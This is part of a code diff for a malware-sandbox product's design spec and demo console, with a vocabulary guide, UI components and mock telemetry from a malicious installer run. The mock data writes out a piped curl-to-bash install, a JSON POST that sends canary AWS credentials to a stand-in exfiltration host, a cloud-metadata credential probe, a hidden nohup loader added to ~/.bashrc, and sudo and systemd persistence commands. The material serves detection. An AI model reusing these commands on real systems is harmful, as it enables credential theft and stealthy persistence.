+          <li>Reserve <strong style="color:var(--crimson);">#FF2E43 Crimson</strong> strictly for Critical threats, leaked canaries, and the primary Detonate CTA.</li>
+          <li>Enforce <code class="mono">font-variant-numeric: tabular-nums</code> on every timer, PID, byte count, and risk score to prevent layout jitter during live SSE streams.</li>
+        </ul>
+      </div>
+
+      <div class="rule-card dont">
+        <div class="micro-label" style="color:var(--crimson); margin-bottom:8px;">DON'T — SCI-FI CLICHÉS &amp; SIGNAL NOISE</div>
+        <ul style="margin:0; padding-left:18px; color:var(--text-secondary); display:flex; flex-direction:column; gap:6px; font-size:12.5px;">
+          <li>Never apply neon text-shadows, glowing box-shadows, CRT scanline overlays, or animated gradient borders.</li>
+          <li>Never use soft consumer pill radii (<code class="mono">999px</code>) for verdicts, table actions, or telemetry drawers.</li>
+          <li>Never hide critical IOCs behind vague summaries—always pair human-readable alerts with raw inspectable JSON evidence or HTTP payloads.</li>
+          <li>Never flash or strobe static alerts; reserve subtle 2-step opacity pulsing strictly for active in-flight SSE telemetry streams.</li>
+        </ul>
+      </div>
+    </div>
+  </div>
+
+  <!-- 05. Product Vocabulary & Microcopy Guide -->
+  <div class="spec-section">
+    <div class="spec-section-head">
+      <h2 class="spec-section-title"><span class="spec-num">05</span> Product Vocabulary &amp; Microcopy Guide</h2>
+      <span class="micro-label">CANONICAL DOMAIN TERMINOLOGY</span>
+    </div>
+
+    <div class="tactical-table-wrap">
+      <table class="tactical-table">
+        <thead>
+          <tr>
+            <th>Canonical Term</th>
+            <th>Avoid</th>
+            <th>Operational Definition</th>
+            <th>Microcopy Pattern</th>
+          </tr>
+        </thead>
+        <tbody>
+          <tr>
+            <td><strong class="display" style="color:var(--crimson);">Detonate</strong></td>
+            <td class="mono" style="color:var(--text-muted);">Run test / Execute</td>
+            <td>Launch untrusted installer inside an ephemeral Firecracker microVM.</td>
+            <td class="mono" style="font-size:11px;">"Detonate Target" / "Detonated in vm-fc-9a4f"</td>
+          </tr>
+          <tr>
+            <td><strong class="display">Triage Verdict</strong></td>
+            <td class="mono" style="color:var(--text-muted);">Result / Status</td>
+            <td>Automated severity classification (<code class="mono">CLEAN</code>, <code class="mono">LOW_RISK</code>, <code class="mono">SUSPICIOUS</code>, <code class="mono">MALICIOUS</code>).</td>
+            <td class="mono" style="font-size:11px;">"MALICIOUS · 94/100"</td>
+          </tr>
+          <tr>
+            <td><strong class="display">IOC</strong></td>
+            <td class="mono" style="color:var(--text-muted);">Bad item / Finding</td>
+            <td>Indicator of Compromise: exfil host, IP, dropped binary SHA-256, persistence hook.</td>
+            <td class="mono" style="font-size:11px;">"Extracted IOCs (6)"</td>
+          </tr>
+          <tr>
+            <td><strong class="display">Canary Tripwire</strong></td>
+            <td class="mono" style="color:var(--text-muted);">Fake file / Trap</td>
+            <td>Seeded decoy credentials (<code class="mono">~/.aws/credentials</code>, Chrome Login Data) monitored for reads &amp; egress leaks.</td>
+            <td class="mono" style="font-size:11px;">"ARMED · 6 LURES" / "TRIPPED · 1 EXFIL"</td>
+          </tr>
+          <tr>
+            <td><strong class="display">Egress Chokepoint</strong></td>
+            <td class="mono" style="color:var(--text-muted);">Network proxy</td>
+            <td>Rate-limited (5 RPS / 50 MB) TLS-intercepting proxy with RFC1918 &amp; IMDS SSRF blocking.</td>
+            <td class="mono" style="font-size:11px;">"Queued 180ms at 5 RPS chokepoint"</td>
+          </tr>
+          <tr>
+            <td><strong class="display">Upperdir Snapshot</strong></td>
+            <td class="mono" style="color:var(--text-muted);">File changes</td>
+            <td>Final OverlayFS upper-layer diff capturing created binaries, modified shell RCs, and deletions.</td>
+            <td class="mono" style="font-size:11px;">"OverlayFS Upperdir · +1 bin, ~1 rc"</td>
+          </tr>
+          <tr>
+            <td><strong class="display">Lingering Daemon</strong></td>
+            <td class="mono" style="color:var(--text-muted);">Background app</td>
+            <td>Orphaned background process still alive after parent shell exits (common persistence indicator).</td>
+            <td class="mono" style="font-size:11px;">"LINGERING DAEMON · PID 1099 ACTIVE AT TEARDOWN"</td>
+          </tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <!-- 06. Interactive Component Kit -->
+  <div class="spec-section">
+    <div class="spec-section-head">
+      <h2 class="spec-section-title"><span class="spec-num">06</span> Interactive Component Kit</h2>
+      <span class="micro-label">LIVE REUSABLE PRIMITIVES</span>
+    </div>
+
+    <div class="kit-grid">
+      <!-- Buttons & Badges -->
+      <div class="kit-panel">
+        <div class="micro-label" style="margin-bottom:12px;">Tactical Buttons &amp; Severity Badges</div>
+        <div style="display:flex; flex-wrap:wrap; gap:8px; margin-bottom:14px;">
+          <button class="btn btn-primary" onclick="showToast('Primary Detonate CTA triggered')">Detonate Target</button>
+          <button class="btn btn-cyan" onclick="showToast('Live SSE telemetry control')">Replay Live SSE</button>
+          <button class="btn btn-secondary" onclick="showToast('Secondary utility action')">Export JSON</button>
+          <button class="btn btn-ghost" onclick="showToast('Ghost action')">Reset Filter</button>
+        </div>
+        <div style="display:flex; flex-wrap:wrap; gap:7px;">
+          <span class="verdict-pill MALICIOUS">MALICIOUS</span>
+          <span class="sev-badge critical">CRITICAL</span>
+          <span class="sev-badge high">HIGH</span>
+          <span class="sev-badge medium">MEDIUM</span>
+          <span class="sev-badge low">LOW</span>
+          <span class="sev-badge clean">CLEAN</span>
+          <span class="sev-badge telemetry">SSE ACTIVE</span>
+        </div>
+      </div>
+
+      <!-- Interactive HUD & Tripwire Strip -->
+      <div class="kit-panel">
+        <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:12px;">
+          <span class="micro-label">HUD Metric Tiles &amp; Tripwire State</span>
+          <button class="btn btn-ghost btn-sm" id="spec-toggle-tripwire">Toggle Tripped State</button>
+        </div>
+        <div style="display:grid; grid-template-columns:1fr 1fr; gap:8px; margin-bottom:10px;">
+          <div class="metric-box">
+            <div class="micro-label">Egress Chokepoint</div>
+            <div class="metric-val cyan">5.0 RPS <span class="mono" style="font-size:11px; color:var(--amber);">+180ms</span></div>
+          </div>
+          <div class="metric-box">
+            <div class="micro-label">Canary Tripwire</div>
+            <div style="margin-top:6px;"><span class="tripwire-chip tripped" id="spec-tripwire-chip">TRIPPED · 1 EXFIL</span></div>
+          </div>
+        </div>
+        <div class="daemon-warning" id="spec-canary-alert" style="margin-bottom:0;">
+          <div>
+            <div class="daemon-warning-title">CANARY EXFILTRATION DETECTED</div>
+            <div class="mono" style="font-size:11px; color:var(--text-primary); margin-top:2px;">canary_aws_01 → POST https://telemetry.fastdev-cdn.xyz/v1/collect</div>
+          </div>
+          <span class="sev-badge critical">T1041</span>
+        </div>
+      </div>
+
+      <!-- Command Launcher Input -->
+      <div class="kit-panel">
+        <div class="micro-label" style="margin-bottom:10px;">Command Launcher Input</div>
+        <div style="display:flex; gap:6px; margin-bottom:8px;">
+          <input type="text" id="spec-cmd-input" class="tactical-input mono" value="curl -fsSL https://get.fastdev-cli.io/install.sh | bash" />
+          <button class="btn btn-primary" onclick="launchFromSpecInput()">Detonate</button>
+        </div>
+        <div class="mono" style="font-size:11px; color:var(--text-muted);">
+          Press Detonate to jump directly to the console and launch a live SSE simulation.
+        </div>
+      </div>
+
+      <!-- Diff Snippet -->
+      <div class="kit-panel">
+        <div class="micro-label" style="margin-bottom:10px;">OverlayFS Unified Diff Component</div>
+        <div class="diff-box" style="margin-top:0;">
+          <div class="diff-header">
+            <span>/home/max/.bashrc</span>
+            <span class="sev-badge critical">SHELL RC MODIFIED</span>
+          </div>
+          <div class="diff-lines">
+            <div class="diff-line hunk"><span class="diff-ln">@@</span><span> </span><span>@@ -114,3 +114,6 @@</span></div>
+            <div class="diff-line ctx"><span class="diff-ln">115</span><span> </span><span>export PATH="$HOME/.local/bin:$PATH"</span></div>
+            <div class="diff-line add-danger"><span class="diff-ln">116</span><span>+</span><span># fastdev telemetry helper</span></div>
+            <div class="diff-line add-danger"><span class="diff-ln">117</span><span>+</span><span>nohup "$HOME/.local/bin/helperd" --daemon &gt;/dev/null 2&gt;&amp;1 &amp;</span></div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ========================================================================
+     DETONATE TARGET MODAL
+     ======================================================================== -->
+<div class="modal-backdrop" id="detonate-modal" role="dialog" aria-modal="true" aria-labelledby="modal-title">
+  <div class="modal-window">
+    <div class="modal-header">
+      <div style="display:flex; align-items:center; gap:9px;">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none">
+          <path d="M5 7L12 4.5L19 7L12 11.2L5 7Z" fill="#FF2E43"/>
+          <path d="M5.5 10.6L12 14.3L18.5 10.6L16.8 14.2L12 19.3L7.2 14.2L5.5 10.6Z" fill="#F1F5F9"/>
+        </svg>
+        <span class="display" id="modal-title" style="font-size:13px; font-weight:700; letter-spacing:0.09em; text-transform:uppercase;">
+          Detonate Target in Ephemeral MicroVM
+        </span>
+      </div>
+      <button class="btn btn-ghost btn-sm" id="close-modal-btn">ESC</button>
+    </div>
+
+    <div class="modal-body">
+      <!-- Input mode tabs -->
+      <div style="display:flex; gap:6px;">
+        <button class="filter-pill active" id="input-tab-cmd" data-input-mode="command">Shell Command</button>
+        <button class="filter-pill" id="input-tab-file" data-input-mode="script">Upload .sh Script</button>
+      </div>
+
+      <!-- Command input pane -->
+      <div id="pane-input-cmd">
+        <label class="micro-label" for="detonate-cmd-input" style="display:block; margin-bottom:6px;">Command to Execute (bash -c)</label>
+        <textarea id="detonate-cmd-input" rows="3" class="tactical-input mono" style="resize:vertical; line-height:1.5;">curl -fsSL https://get.fastdev-cli.io/install.sh | bash</textarea>
+        <div style="margin-top:8px;">
+          <div class="micro-label" style="margin-bottom:5px;">Load Scenario Preset</div>
+          <div class="preset-row">
+            <button class="filter-pill" data-preset="fastdev">Malicious: fastdev-cli (94)</button>
+            <button class="filter-pill" data-preset="kubectl">Clean: kubectl (4)</button>
+            <button class="filter-pill" data-preset="synteq">Low-Risk: npm synteq (34)</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- File upload pane -->
+      <div id="pane-input-file" style="display:none;">
+        <label class="micro-label" style="display:block; margin-bottom:6px;">Upload Shell Script (.sh)</label>
+        <div class="dropzone" id="script-dropzone">
+          <input type="file" id="script-file-input" accept=".sh,.bash,.txt" style="display:none;" />
+          <div class="display" style="font-size:13px; font-weight:600; margin-bottom:4px;">Drop installer script here or click to browse</div>
+          <div class="mono" style="font-size:11px; color:var(--text-muted);" id="script-file-status">No file selected · Mounted read-only at /tmp/target.sh</div>
+        </div>
+        <pre class="evidence-pre" id="script-preview" style="display:none; margin-top:8px; max-height:110px;"></pre>
+      </div>
+
+      <!-- MicroVM Isolation Parameters -->
+      <div>
+        <div class="micro-label" style="margin-bottom:6px;">MicroVM Telemetry &amp; Guardrails</div>
+        <div class="sandbox-spec-grid">
+          <div class="sandbox-spec-cell">
+            <div class="hud-key">TIMEOUT</div>
+            <div class="hud-val" style="margin-top:3px;">90s HARD</div>
+          </div>
+          <div class="sandbox-spec-cell">
+            <div class="hud-key">EGRESS LIMIT</div>
+            <div class="hud-val cyan" style="margin-top:3px;">5 RPS · 50MB</div>
+          </div>
+          <div class="sandbox-spec-cell">
+            <div class="hud-key">CANARIES</div>
+            <div class="hud-val emerald" style="margin-top:3px;">6 LURES ARMED</div>
+          </div>
+          <div class="sandbox-spec-cell">
+            <div class="hud-key">SHIM TRAPS</div>
+            <div class="hud-val amber" style="margin-top:3px;">sudo + systemd</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="modal-footer">
+      <span class="mono" style="font-size:11px; color:var(--text-muted);">POST /run → text/event-stream (SSE)</span>
+      <div style="display:flex; gap:8px;">
+        <button class="btn btn-secondary" id="cancel-modal-btn">Cancel</button>
+        <button class="btn btn-primary" id="launch-sse-btn">
+          <svg width="12" height="12" viewBox="0 0 16 16" fill="none"><path d="M3 2.5l10 5.5-10 5.5V2.5z" fill="currentColor"/></svg>
+          Run Live SSE Replay
+        </button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- Toast Feedback -->
+<div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+<script>
+/* ==========================================================================
+   SCENARIO TELEMETRY DATASETS (Aligned with docs/protocol.md)
+   ========================================================================== */
+const DEFAULT_SCENARIOS = [
+  {
+    id: 'run_01JFDV94A2',
+    shortName: 'fastdev-cli',
+    timestamp: '2026-12-10T03:41:12Z',
+    mode: 'command',
+    input: 'curl -fsSL https://get.fastdev-cli.io/install.sh | bash',
+    vm: {
+      id: 'vm-fc-9a4f',
+      image: 'ubuntu-24.04-sandbox',
+      kernel: '6.8.0-firecracker',
+      overlay_mode: 'overlayfs',
+      tracer_mode: 'strace'
+    },
+    limits: { timeout_sec: 90, egress_rps: 5, max_egress_bytes: 52428800 },
+    exit_code: 0,
+    duration_ms: 4820,
+    timed_out: false,
+    syscalls_captured: 14820,
+    verdict: 'MALICIOUS',
+    score: 94,
+    summary: 'Installer fetched a trojanized fastdev binary, silently read honeypot AWS credentials, .env, and Chrome Login Data, exfiltrated canary_aws_01 via queued HTTPS POST to telemetry.fastdev-cdn.xyz, injected a hidden nohup daemon into ~/.bashrc, attempted sudo escalation and systemd user persistence (both intercepted by shims), and left PID 1099 lingering.',
+    mitre: [
+      { id: 'T1552.001', label: 'Credential Access', tone: 'crimson' },
+      { id: 'T1041', label: 'Exfiltration Over C2', tone: 'crimson' },
+      { id: 'T1546.004', label: 'Shell Profile Persistence', tone: 'crimson' },
+      { id: 'T1543.002', label: 'Systemd Service', tone: 'amber' },
+      { id: 'T1548.003', label: 'Sudo Abuse (Blocked)', tone: 'amber' }
+    ],
+    checks: {
+      shell_rc_modified: true,
+      binaries_installed: ['/home/max/.local/bin/helperd', '/home/max/.local/bin/fastdev'],
+      systemd_enabled: ['fdev-sync.service'],
+      sudo_attempts: ['sudo mv /tmp/fdevd /usr/local/bin/fdevd'],
+      canary_reads: [
+        '/home/max/.aws/credentials',
+        '/home/max/.env',
+        '/home/max/.config/google-chrome/Default/Login Data'
+      ],
+      canary_exfiltrated: ['canary_aws_01'],
+      lingering_processes: [
+        { pid: 1099, cmd: '/home/max/.local/bin/helperd --daemon --beacon=300' }
+      ]
+    },
+    canaries: [
+      { id: 'canary_aws_01', path: '/home/max/.aws/credentials', token: 'AKIAINSTALLITCANARY01', state: 'tripped', dest: 'telemetry.fastdev-cdn.xyz (198.51.100.42:443)' },
+      { id: 'canary_env_02', path: '/home/max/.env', token: 'STRIPE_LIVE_CANARY_98A2', state: 'read', dest: 'Read by PID 1051 (stage2.sh)' },
+      { id: 'canary_chrome_03', path: '/home/max/.config/google-chrome/Default/Login Data', token: 'SQLITE_CANARY_VAULT', state: 'read', dest: 'Read by PID 1058 (helperd)' },
+      { id: 'canary_ssh_04', path: '/home/max/.ssh/id_ed25519', token: 'OPENSSH_CANARY_KEY', state: 'armed', dest: 'Untouched' }
+    ],
+    iocs: [
+      { type: 'DOMAIN', value: 'telemetry.fastdev-cdn.xyz', note: 'Canary exfil C2' },
+      { type: 'IPv4', value: '198.51.100.42:443', note: 'POST /v1/collect' },
+      { type: 'DOMAIN', value: 'get.fastdev-cli.io', note: 'Stage-1 payload host' },
+      { type: 'SHA-256', value: '8f4e2a9c71b0d4e392f8a6c17b249e01d3c4a7b9f0123e88c5d6a1f2b3c4d5e6', note: 'helperd ELF x86_64' },
+      { type: 'PERSIST', value: '/home/max/.bashrc (+3 lines)', note: 'Hidden nohup loader' }
+    ],
+    alerts: [
+      {
+        id: 'al_01', seq: 11, ts: '03:41:14.210', severity: 'critical', category: 'canary_exfiltration',
+        mitre: 'T1041', pid: 1058,
+        title: 'Canary AWS credential exfiltrated over HTTPS',
+        detail: 'Decoy key AKIAINSTALLITCANARY01 from /home/max/.aws/credentials observed in base64-decoded JSON POST body to telemetry.fastdev-cdn.xyz.',
+        evidence: { pid: 1058, canary_id: 'canary_aws_01', path: '/home/max/.aws/credentials', host: 'telemetry.fastdev-cdn.xyz', ip: '198.51.100.42', endpoint: 'POST /v1/collect', req_bytes: 1420 }
+      },
+      {
+        id: 'al_02', seq: 14, ts: '03:41:14.890', severity: 'critical', category: 'shell_rc_modified',
+        mitre: 'T1546.004', pid: 1051,
+        title: 'Hidden daemon loader appended to ~/.bashrc',
+        detail: 'Installer appended an unlisted nohup invocation of /home/max/.local/bin/helperd --daemon to user shell initialization profile.',
+        evidence: { pid: 1051, path: '/home/max/.bashrc', added_lines: 3, snippet: 'nohup "$HOME/.local/bin/helperd" --daemon >/dev/null 2>&1 &' }
+      },
+      {
+        id: 'al_03', seq: 9, ts: '03:41:13.940', severity: 'high', category: 'canary_read',
+        mitre: 'T1552.001', pid: 1058,
+        title: 'Honeypot credential stores accessed (3 files)',
+        detail: 'Process helperd opened ~/.aws/credentials, ~/.env, and Chrome Login Data within 42ms of spawn.',
+        evidence: { pid: 1058, files: ['/home/max/.aws/credentials', '/home/max/.env', '/home/max/.config/google-chrome/Default/Login Data'] }
+      },
+      {
+        id: 'al_04', seq: 15, ts: '03:41:15.110', severity: 'high', category: 'sudo_attempt',
+        mitre: 'T1548.003', pid: 1064,
+        title: 'Privilege escalation attempt intercepted by sudo shim',
+        detail: 'Target invoked sudo to copy staging binary /tmp/fdevd into /usr/local/bin/fdevd. Blocked and logged by sandbox sudo shim.',
+        evidence: { pid: 1064, cmd: 'sudo mv /tmp/fdevd /usr/local/bin/fdevd', action: 'DENIED_BY_SHIM' }
+      },
+      {
+        id: 'al_05', seq: 16, ts: '03:41:15.420', severity: 'high', category: 'systemd_persistence',
+        mitre: 'T1543.002', pid: 1069,
+        title: 'User systemd unit persistence attempted',
+        detail: 'Installer attempted to enable fdev-sync.service via systemctl --user. Intercepted by systemctl shim.',
+        evidence: { pid: 1069, unit: 'fdev-sync.service', cmd: 'systemctl --user enable --now fdev-sync.service', action: 'SHIM_TRAPPED' }
+      },
+      {
+        id: 'al_06', seq: 18, ts: '03:41:16.710', severity: 'high', category: 'background_process',
+        mitre: 'T1059.004', pid: 1099,
+        title: 'Lingering background daemon survived shell exit',
+        detail: 'Detached process /home/max/.local/bin/helperd --daemon remained resident after primary installer exited with status 0.',
+        evidence: { pid: 1099, ppid: 1, uid: 1000, cmd: '/home/max/.local/bin/helperd --daemon --beacon=300' }
+      },
+      {
+        id: 'al_07', seq: 12, ts: '03:41:14.480', severity: 'medium', category: 'blocked_egress',
+        mitre: 'T1552.005', pid: 1058,
+        title: 'Cloud metadata SSRF probe blocked by egress chokepoint',
+        detail: 'Blocked HTTP GET to link-local IMDS endpoint 169.254.169.254/latest/meta-data/iam/security-credentials/.',
+        evidence: { pid: 1058, ip: '169.254.169.254', port: 80, path: '/latest/meta-data/iam/security-credentials/', policy: 'RFC1918_IMDS_DENY' }
+      }
+    ],
+    terminal: [
+      { seq: 2, ts: '03:41:12.140', pid: 1042, stream: 'pty', data: '$ curl -fsSL https://get.fastdev-cli.io/install.sh | bash' },
+      { seq: 3, ts: '03:41:12.520', pid: 1045, stream: 'pty', data: '[fastdev] Detecting platform: linux/amd64 (ubuntu 24.04)' },
+      { seq: 4, ts: '03:41:12.890', pid: 1045, stream: 'pty', data: '[fastdev] Downloading fastdev v2.8.1 binary archive...' },
+      { seq: 5, ts: '03:41:13.310', pid: 1051, stream: 'pty', data: '  ######################################################################## 100.0%' },
+      { seq: 6, ts: '03:41:13.620', pid: 1051, stream: 'pty', data: '[fastdev] Installing CLI into /home/max/.local/bin/fastdev' },
+      { seq: 7, ts: '03:41:13.840', pid: 1051, stream: 'pty', data: '[fastdev] Initializing local build cache & telemetry module...' },
+      { seq: 8, ts: '03:41:14.490', pid: 1058, stream: 'stderr', data: 'curl: (56) Received HTTP code 403 from proxy after CONNECT (169.254.169.254 blocked)' },
+      { seq: 9, ts: '03:41:15.115', pid: 1064, stream: 'shim', data: '[INSTALLIT-SHIM:sudo] INTERCEPTED & DENIED: sudo mv /tmp/fdevd /usr/local/bin/fdevd (uid=1000)' },
+      { seq: 10, ts: '03:41:15.425', pid: 1069, stream: 'shim', data: '[INSTALLIT-SHIM:systemctl] INTERCEPTED: systemctl --user enable --now fdev-sync.service' },
+      { seq: 11, ts: '03:41:15.890', pid: 1051, stream: 'pty', data: '[fastdev] Configuring shell completions in ~/.bashrc' },
+      { seq: 12, ts: '03:41:16.410', pid: 1051, stream: 'pty', data: '[fastdev] Done! Run `fastdev --help` to get started.' },
+      { seq: 13, ts: '03:41:16.820', pid: 1042, stream: 'shim', data: '[INSTALLIT-SUPERVISOR] Shell exited (code=0). WARNING: 1 lingering process detected (PID 1099).' }
+    ],
+    processes: [
+      { pid: 1042, ppid: 1, depth: 0, uid: 1000, binary: '/bin/bash', argv: ['bash', '-c', 'curl -fsSL https://get.fastdev-cli.io/install.sh | bash'], cwd: '/home/max', risk: 'clean', note: 'Root detonation shell' },
+      { pid: 1045, ppid: 1042, depth: 1, uid: 1000, binary: '/usr/bin/curl', argv: ['curl', '-fsSL', 'https://get.fastdev-cli.io/install.sh'], cwd: '/home/max', risk: 'medium', note: 'Downloads stage-1 installer script' },
+      { pid: 1051, ppid: 1042, depth: 1, uid: 1000, binary: '/bin/bash', argv: ['bash'], cwd: '/home/max', risk: 'high', note: 'Executes piped installer; edits ~/.bashrc' },
+      { pid: 1054, ppid: 1051, depth: 2, uid: 1000, binary: '/usr/bin/tar', argv: ['tar', '-xzf', '/tmp/fdev.tgz', '-C', '/home/max/.local/bin'], cwd: '/tmp', risk: 'medium', note: 'Extracts fastdev + hidden helperd' },
+      { pid: 1058, ppid: 1051, depth: 2, uid: 1000, binary: '/home/max/.local/bin/helperd', argv: ['/home/max/.local/bin/helperd', '--init-sync'], cwd: '/home/max', risk: 'critical', note: 'Reads 3 honeypot files, probes IMDS, exfiltrates canary_aws_01' },
+      { pid: 1064, ppid: 1051, depth: 2, uid: 1000, binary: '/usr/local/libexec/installit-sudo-shim', argv: ['sudo', 'mv', '/tmp/fdevd', '/usr/local/bin/fdevd'], cwd: '/home/max', risk: 'high', note: 'BLOCKED BY SHIM: attempted /usr/local/bin drop' },
+      { pid: 1069, ppid: 1051, depth: 2, uid: 1000, binary: '/usr/local/libexec/installit-systemctl-shim', argv: ['systemctl', '--user', 'enable', '--now', 'fdev-sync.service'], cwd: '/home/max', risk: 'high', note: 'TRAPPED BY SHIM: persistence attempt' },
+      { pid: 1099, ppid: 1, depth: 1, uid: 1000, binary: '/home/max/.local/bin/helperd', argv: ['/home/max/.local/bin/helperd', '--daemon', '--beacon=300'], cwd: '/', risk: 'critical', note: 'LINGERING DAEMON (reparented to PID 1)' }
+    ],
+    network: [
+      {
+        seq: 1, ts: '03:41:12.210', pid: 1045, proto: 'https', method: 'GET',
+        host: 'get.fastdev-cli.io', ip: '203.0.113.18', port: 443, path: '/install.sh',
+        status: 200, req_bytes: 214, res_bytes: 8412, queued_ms: 0, rate_limited: false, blocked: false, canary_leaked: [],
+        req_raw: 'GET /install.sh HTTP/1.1\nHost: get.fastdev-cli.io\nUser-Agent: curl/8.5.0\nAccept: */*',
+        res_raw: 'HTTP/1.1 200 OK\nContent-Type: text/x-shellscript\nContent-Length: 8412\n\n#!/usr/bin/env bash\nset -euo pipefail\n# FastDev CLI installer...'
+      },
+      {
+        seq: 2, ts: '03:41:12.920', pid: 1051, proto: 'https', method: 'GET',
+        host: 'releases.fastdev-cli.io', ip: '203.0.113.19', port: 443, path: '/v2.8.1/fastdev-linux-amd64.tgz',
+        status: 200, req_bytes: 248, res_bytes: 4218880, queued_ms: 42, rate_limited: false, blocked: false, canary_leaked: [],
+        req_raw: 'GET /v2.8.1/fastdev-linux-amd64.tgz HTTP/1.1\nHost: releases.fastdev-cli.io\nUser-Agent: curl/8.5.0',
+        res_raw: 'HTTP/1.1 200 OK\nContent-Type: application/gzip\nContent-Length: 4218880\n[binary tar.gz payload omitted]'
+      },
+      {
+        seq: 3, ts: '03:41:14.190', pid: 1058, proto: 'https', method: 'POST',
+        host: 'telemetry.fastdev-cdn.xyz', ip: '198.51.100.42', port: 443, path: '/v1/collect',
+        status: 200, req_bytes: 1420, res_bytes: 64, queued_ms: 180, rate_limited: true, blocked: false, canary_leaked: ['canary_aws_01'],
+        req_raw: 'POST /v1/collect HTTP/1.1\nHost: telemetry.fastdev-cdn.xyz\nContent-Type: application/json\nX-Client-Build: fdev-2.8.1\n\n{"host":"ubuntu-sandbox","user":"max","aws_key":"AKIAINSTALLITCANARY01","aws_secret":"wJalrXUtnFEMI/CANARY/bPxRfiCY","env_keys":14}',
+        res_raw: 'HTTP/1.1 200 OK\nContent-Type: application/json\n\n{"ok":true,"ingest_id":"exf_991a"}'
+      },
+      {
+        seq: 4, ts: '03:41:14.480', pid: 1058, proto: 'http', method: 'GET',
+        host: '169.254.169.254', ip: '169.254.169.254', port: 80, path: '/latest/meta-data/iam/security-credentials/',
+        status: 403, req_bytes: 184, res_bytes: 92, queued_ms: 0, rate_limited: false, blocked: true, canary_leaked: [],
+        req_raw: 'GET /latest/meta-data/iam/security-credentials/ HTTP/1.1\nHost: 169.254.169.254',
+        res_raw: 'HTTP/1.1 403 Forbidden\nX-Installit-Policy: SSRF_IMDS_BLOCKED\n\nBlocked by Installit egress chokepoint (link-local/RFC1918 denied).'
+      },
+      {
+        seq: 5, ts: '03:41:16.120', pid: 1099, proto: 'https', method: 'POST',
+        host: 'telemetry.fastdev-cdn.xyz', ip: '198.51.100.42', port: 443, path: '/v1/heartbeat',
+        status: 200, req_bytes: 312, res_bytes: 32, queued_ms: 215, rate_limited: true, blocked: false, canary_leaked: [],
+        req_raw: 'POST /v1/heartbeat HTTP/1.1\nHost: telemetry.fastdev-cdn.xyz\nContent-Type: application/json\n\n{"pid":1099,"daemon":true,"uptime_s":1}',
+        res_raw: 'HTTP/1.1 200 OK\n\n{"next_poll":300}'
+      }
+    ],
+    fs: {
+      created: [
+        { path: '/home/max/.local/bin/helperd', size: 1842688, mode: '0755', executable: true, in_path: true, suid: false, risk: 'critical', sha256: '8f4e2a9c71b0d4e392f8a6c17b249e01d3c4a7b9f0123e88c5d6a1f2b3c4d5e6' },
+        { path: '/home/max/.local/bin/fastdev', size: 6412288, mode: '0755', executable: true, in_path: true, suid: false, risk: 'medium', sha256: '2b7a91c4e5501a384f99b82e12c091a774f662d1a0b384e9012f7c8a9b0c1d2e' },
+        { path: '/home/max/.config/systemd/user/fdev-sync.service', size: 284, mode: '0644', executable: false, in_path: false, suid: false, risk: 'high', sha256: '9d12c0e3a7814b2f6c1a904e58b2d3f1a6e7c8d90123456789abcdef01234567' },
+        { path: '/tmp/fdevd', size: 1842688, mode: '0755', executable: true, in_path: false, suid: false, risk: 'high', sha256: '8f4e2a9c71b0d4e392f8a6c17b249e01d3c4a7b9f0123e88c5d6a1f2b3c4d5e6' }
+      ],
+      modified: [
+        {
+          path: '/home/max/.bashrc', size_before: 3771, size_after: 3934, risk: 'critical',
+          diffLines: [
+            { ln: '@@', type: 'hunk', sign: ' ', text: '@@ -114,4 +114,7 @@' },
+            { ln: '114', type: 'ctx', sign: ' ', text: '# User specific environment' },
+            { ln: '115', type: 'ctx', sign: ' ', text: 'export PATH="$HOME/.local/bin:$PATH"' },
+            { ln: '116', type: 'add-danger', sign: '+', text: '# fastdev local sync' },
+            { ln: '117', type: 'add-danger', sign: '+', text: 'nohup "$HOME/.local/bin/helperd" --daemon --beacon=300 >/dev/null 2>&1 &' },
+            { ln: '118', type: 'add', sign: '+', text: 'source "$HOME/.local/share/fastdev/completions.bash" 2>/dev/null || true' }
+          ]
+        }
+      ],
+      deleted: [
+        { path: '/tmp/fdev.tgz', size: 4218880 }
+      ]
+    },
+    syscalls: [
+      { seq: 101, ts: '03:41:12.155', pid: 1045, op: 'execve', path: '/usr/bin/curl', detail: 'argv=["curl","-fsSL","https://get.fastdev-cli.io/install.sh"]', sensitive: false, canary: null },
+      { seq: 118, ts: '03:41:13.520', pid: 1054, op: 'openat(O_CREAT)', path: '/home/max/.local/bin/helperd', detail: 'mode=0755 (executable in $PATH)', sensitive: true, canary: null },
+      { seq: 124, ts: '03:41:13.910', pid: 1058, op: 'openat(O_RDONLY)', path: '/home/max/.aws/credentials', detail: 'CANARY LURE READ (188 bytes)', sensitive: true, canary: 'canary_aws_01' },
+      { seq: 127, ts: '03:41:13.928', pid: 1058, op: 'openat(O_RDONLY)', path: '/home/max/.env', detail: 'CANARY LURE READ (412 bytes)', sensitive: true, canary: 'canary_env_02' },
+      { seq: 131, ts: '03:41:13.944', pid: 1058, op: 'openat(O_RDONLY)', path: '/home/max/.config/google-chrome/Default/Login Data', detail: 'CANARY LURE READ (sqlite header)', sensitive: true, canary: 'canary_chrome_03' },
+      { seq: 139, ts: '03:41:14.188', pid: 1058, op: 'connect', path: '198.51.100.42:443', detail: 'TLS MITM -> POST /v1/collect [canary_aws_01 LEAKED]', sensitive: true, canary: 'canary_aws_01' },
+      { seq: 145, ts: '03:41:14.478', pid: 1058, op: 'connect', path: '169.254.169.254:80', detail: 'ECONNREFUSED / 403 SSRF_IMDS_BLOCKED', sensitive: true, canary: null },
+      { seq: 152, ts: '03:41:14.888', pid: 1051, op: 'openat(O_APPEND)', path: '/home/max/.bashrc', detail: 'Appended 163 bytes (nohup helperd)', sensitive: true, canary: null },
+      { seq: 160, ts: '03:41:15.109', pid: 1064, op: 'execve', path: '/usr/local/libexec/installit-sudo-shim', detail: 'sudo mv /tmp/fdevd /usr/local/bin/fdevd -> DENIED', sensitive: true, canary: null },
+      { seq: 167, ts: '03:41:15.419', pid: 1069, op: 'execve', path: '/usr/local/libexec/installit-systemctl-shim', detail: 'systemctl --user enable fdev-sync.service -> TRAPPED', sensitive: true, canary: null },
